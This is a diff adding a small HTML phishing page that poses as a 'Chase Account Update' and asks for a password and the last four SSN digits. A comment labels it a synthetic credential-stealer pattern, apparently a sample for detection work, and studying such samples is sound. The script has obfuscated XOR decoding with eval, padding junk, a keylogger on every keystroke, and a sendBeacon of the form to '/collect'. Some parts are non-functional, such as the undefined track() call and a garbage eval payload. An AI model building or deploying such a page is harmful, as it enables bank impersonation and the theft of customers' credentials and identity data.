@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html><head><title>Chase Account Update</title></head><body>
+<form action="/verify" method="post" onsubmit="return track(this)">
+  <input type="password" name="pwd">
+  <input type="text" name="ssn_last4">
+</form>
+<script>
+// Heavily obfuscated credential stealer pattern (synthetic).
+var _0x4a2f=['\x01\x02','\x03\x04'];
+function _decode(s){var r='';for(var i=0;i<s.length;i++){r+=String.fromCharCode(s.charCodeAt(i)^0x5a);}return r;}
+eval(_decode("aGVsbG8="));
+var blob="QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVo=".repeat(20);
+document.onkeydown=function(e){window._k=(window._k||'')+e.key;};
+navigator.sendBeacon('/collect', new Blob([document.querySelector('form').outerHTML]));
+</script>
+</body></html>
